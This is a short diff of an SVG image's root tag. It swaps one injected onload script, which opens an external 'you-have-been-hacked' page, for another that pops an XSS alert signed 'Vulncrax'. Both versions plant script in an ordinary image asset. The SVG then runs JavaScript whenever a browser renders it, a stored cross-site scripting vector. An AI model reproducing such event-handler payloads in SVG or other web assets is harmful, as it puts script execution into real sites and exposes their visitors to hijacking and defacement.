@@ -10,7 +10,7 @@
    xmlns:xlink="http://www.w3.org/1999/xlink"
    xmlns="http://www.w3.org/2000/svg"
    xmlns:svg="http://www.w3.org/2000/svg"
-   preserveAspectRatio="xMidYMid meet" onload="window.open('https://jasperbernaers.com/you-have-been-hacked-fullscreen/?p=breach&r=3', '_blank')">
+   preserveAspectRatio="xMidYMid meet" onload="alert('xxs By Vulncrax')">
   <defs
      id="defs39719">
     <linearGradient
